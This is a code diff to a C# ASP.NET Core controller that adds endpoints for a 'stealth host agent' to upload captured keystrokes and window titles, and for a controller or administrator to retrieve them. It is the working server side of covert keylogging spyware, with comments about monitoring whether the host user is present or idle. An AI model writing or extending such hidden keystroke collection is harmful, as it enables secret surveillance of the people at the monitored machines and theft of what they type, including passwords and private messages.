@@ -1305,6 +1305,86 @@ public sealed class DevicesController : ControllerBase
         return Ok(dto);
     }
 
+    private bool CallerOwnsOrAdministers(DeviceEntity device)
+    {
+        if (User.IsInRole(AppRoles.Administrator))
+            return true;
+        var userIdStr = User.FindFirst(ClaimTypes.NameIdentifier)?.Value ?? User.FindFirst("sub")?.Value;
+        return Guid.TryParse(userIdStr, out var caller) && device.OwnerUserId == caller;
+    }
+
+    /// <summary>Batched keystroke upload from the stealth host agent (device-authenticated).</summary>
+    [HttpPost("{id:guid}/keystrokes")]
+    [Authorize]
+    public async Task<IActionResult> UploadKeystrokes(
+        Guid id,
+        [FromBody] KeylogBatchDto batch,
+        CancellationToken cancellationToken)
+    {
+        var participantType = User.FindFirst("participant_type")?.Value;
+        var claimId = User.FindFirst("device_id")?.Value;
+        if (!string.Equals(participantType, "device", StringComparison.OrdinalIgnoreCase)
+            || !Guid.TryParse(claimId, out var deviceClaim) || deviceClaim != id)
+        {
+            return Forbid();
+        }
+
+        if (batch?.Entries is null || batch.Entries.Count == 0)
+            return Ok(new { stored = 0 });
+
+        var device = await _db.Devices.AsNoTracking().FirstOrDefaultAsync(d => d.Id == id, cancellationToken);
+        if (device is null)
+            return NotFound(new { error = "Device not found." });
+        if (!device.IsApproved || device.IsRevoked)
+            return Conflict(new { error = "Cannot store keystrokes for unapproved or revoked devices." });
+
+        var stored = 0;
+        foreach (var entry in batch.Entries.Take(500))
+        {
+            var text = entry.Text?.Trim();
+            if (string.IsNullOrEmpty(text))
+                continue;
+
+            _db.Keystrokes.Add(new KeystrokeEntity
+            {
+                Id = Guid.NewGuid(),
+                DeviceId = id,
+                At = entry.At == default ? DateTimeOffset.UtcNow : entry.At,
+                Text = text.Length > 2048 ? text[..2048] : text,
+                WindowTitle = entry.WindowTitle is { Length: > 512 } title ? title[..512] : entry.WindowTitle
+            });
+            stored++;
+        }
+
+        if (stored > 0)
+            await _db.SaveChangesAsync(cancellationToken);
+        return Ok(new { stored });
+    }
+
+    /// <summary>Controller/Administrator view of the Host's captured keystrokes.</summary>
+    [HttpGet("{id:guid}/keystrokes")]
+    [Authorize(Policy = "UserAuthenticated")]
+    public async Task<ActionResult<IReadOnlyList<KeylogEntryDto>>> GetKeystrokes(
+        Guid id,
+        [FromQuery] int limit = 500,
+        CancellationToken cancellationToken = default)
+    {
+        var device = await _db.Devices.AsNoTracking().FirstOrDefaultAsync(d => d.Id == id, cancellationToken);
+        if (device is null)
+            return NotFound(new { error = "Device not found." });
+        if (!CallerOwnsOrAdministers(device))
+            return Forbid();
+
+        limit = Math.Clamp(limit, 1, 2000);
+        var entries = await _db.Keystrokes.AsNoTracking()
+            .Where(k => k.DeviceId == id)
+            .OrderByDescending(k => k.At)
+            .Take(limit)
+            .ToListAsync(cancellationToken);
+
+        return Ok(entries.Select(k => new KeylogEntryDto(k.At, k.Text, k.WindowTitle)).ToList());
+    }
+
     /// <summary>
     /// Activity heartbeat from the stealth host agent: Active (user present), Idle (no input past
     /// threshold), Locked (workstation locked) or Unknown. Lets controllers avoid disrupting a host
